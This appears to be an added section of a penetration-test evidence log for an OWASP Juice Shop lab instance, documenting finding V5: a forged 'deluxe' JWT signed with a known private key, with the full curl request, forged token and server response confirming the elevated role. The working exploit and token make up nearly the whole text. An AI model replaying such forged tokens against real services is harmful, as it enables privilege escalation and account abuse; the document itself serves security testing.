@@ -1,0 +1,29 @@
+### V5 — Forged deluxe JWT (CWE-321/347)
+# role=deluxe + deluxeToken, обчислений ВІДОМИМ privateKey
+$ GET /rest/user/whoami?fields=email,role,deluxeToken  (Cookie: token=<forged deluxe>)
+*   Trying 172.19.0.2:3000...
+* Connected to juiceshop (172.19.0.2) port 3000 (#0)
+> GET /rest/user/whoami?fields=email,role,deluxeToken HTTP/1.1
+> Host: juiceshop:3000
+> User-Agent: curl/7.88.1
+> Accept: */*
+> Cookie: token=eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJkYXRhIjp7ImlkIjoxLCJlbWFpbCI6ImF0dGFja2VyQGp1aWNlLXNoLm9wIiwicm9sZSI6ImRlbHV4ZSIsImRlbHV4ZVRva2VuIjoiMWFmYTE0NGJkNTg3ZDVhZGE0NmIzZDgxYWJmOWM0Njc0MGJhZjM2YmI4ZDM1MjJhNzIwZjY5ZDdlZTI4OGFkNCJ9LCJpYXQiOjE3OTc3Nzc4NTUsImV4cCI6MTc5Nzc5OTQ1NX0.SBhtTgsSta4NYfML7tG1x2c8DNndp8OWysC_rIBbgohlqMBFdhqGUuAXQEp5hTLhb3a4U7pxOJlA75gyzy9oMYX6Wq_mGUsci8-ZQPT2MQ3CVcz5fOVEKacLOY8HDGLapXISO1QXVmxpc2f3fSbTpAyTgI9gZpJ2TL3m678UBrI
+> 
+< HTTP/1.1 200 OK
+< Access-Control-Allow-Origin: *
+< X-Content-Type-Options: nosniff
+< X-Frame-Options: SAMEORIGIN
+< Permissions-Policy: payment=(self)
+< X-Recruiting: /#/jobs
+< Set-Cookie: token=eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJkYXRhIjp7ImlkIjoxLCJlbWFpbCI6ImF0dGFja2VyQGp1aWNlLXNoLm9wIiwicm9sZSI6ImRlbHV4ZSIsImRlbHV4ZVRva2VuIjoiMWFmYTE0NGJkNTg3ZDVhZGE0NmIzZDgxYWJmOWM0Njc0MGJhZjM2YmI4ZDM1MjJhNzIwZjY5ZDdlZTI4OGFkNCJ9LCJpYXQiOjE3OTc3Nzc4NTUsImV4cCI6MTc5Nzc5OTQ1NX0.SBhtTgsSta4NYfML7tG1x2c8DNndp8OWysC_rIBbgohlqMBFdhqGUuAXQEp5hTLhb3a4U7pxOJlA75gyzy9oMYX6Wq_mGUsci8-ZQPT2MQ3CVcz5fOVEKacLOY8HDGLapXISO1QXVmxpc2f3fSbTpAyTgI9gZpJ2TL3m678UBrI; Path=/
+< Content-Type: application/json; charset=utf-8
+< Content-Length: 138
+< ETag: W/"8a-m4Sz49T2IF88iZGhlpnt+H7yiho"
+< Vary: Accept-Encoding
+< Date: Sun, 20 Dec 2026 14:44:15 GMT
+< Connection: keep-alive
+< Keep-Alive: timeout=5
+< 
+{ [138 bytes data]
+* Connection #0 to host juiceshop left intact
+{"user":{"email":"attacker@juice-sh.op","role":"deluxe","deluxeToken":"1afa144bd587d5ada46b3d81abf9c46740baf36bb8d3522a720f69d7ee288ad4"}}
